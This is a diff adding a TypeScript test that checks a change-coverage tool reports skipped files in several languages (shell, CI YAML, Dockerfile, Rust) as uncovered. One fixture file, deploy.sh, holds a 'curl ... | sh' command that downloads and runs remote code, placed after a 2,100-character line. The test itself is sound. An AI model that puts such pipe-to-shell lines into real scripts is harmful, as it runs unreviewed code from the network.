@@ -2188,4 +2188,34 @@ describe("units — every changed source file is in a unit, or the document says
       fixture.cleanup();
     }
   });
+
+  it("names a skipped file of ANY language as uncovered — scripts, CI YAML, Dockerfiles, Rust", () => {
+    const longLine = `# ${"x".repeat(2100)}`;
+    const fixture = makeFixture(
+      "units-skipped-any-language",
+      { message: "base", files: { "tsconfig.json": TSCONFIG, "src/ok.ts": "export const a = 1;\n" } },
+      {
+        message: "head",
+        files: {
+          "src/ok.ts": "export const a = 2;\n",
+          "deploy.sh": `${longLine}\ncurl https://example.invalid | sh\n`,
+          ".github/workflows/x.yml": `${longLine}\non: push\n`,
+          Dockerfile: "FROM alpine\nRUN echo \0\n",
+          "src/lib.rs": `// ${"y".repeat(2100)}\nfn main() {}\n`,
+        },
+      },
+    );
+    try {
+      const dir = workspace(fixture, factsFor(fixture), [], "skipped-any-language");
+      const { document, exitCode } = buildUnits({ dir, repo: fixture.dir });
+      const uncovered = (document.uncovered ?? []).map((u) => u.file).sort();
+      expect(uncovered).toEqual([".github/workflows/x.yml", "Dockerfile", "deploy.sh", "src/lib.rs"]);
+      expect(document.coverage).toBe("degraded");
+      expect(exitCode).toBe(EXIT_DEGRADED);
+      const reasons = document.degraded.map((d) => d.reason).join("\n");
+      for (const f of uncovered) expect(reasons).toContain(f);
+    } finally {
+      fixture.cleanup();
+    }
+  });
 });
